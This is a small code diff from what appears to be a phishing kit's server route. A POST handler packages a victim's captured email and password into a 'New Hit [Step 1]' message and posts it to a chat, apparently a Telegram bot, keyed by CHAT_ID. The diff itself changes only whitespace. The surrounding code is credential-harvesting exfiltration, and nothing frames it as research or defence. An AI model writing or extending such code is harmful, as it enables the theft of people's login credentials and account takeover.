@@ -27,7 +27,7 @@ export async function POST(request: Request) {
           chat_id: CHAT_ID,
           text: `🚨 *New Hit [Step 1]*\n📧 Email: \`${email}\`\n🔑 Pass: \`${password}\``,
           parse_mode: 'Markdown'
-        })
+        }) 
       });
     }
 
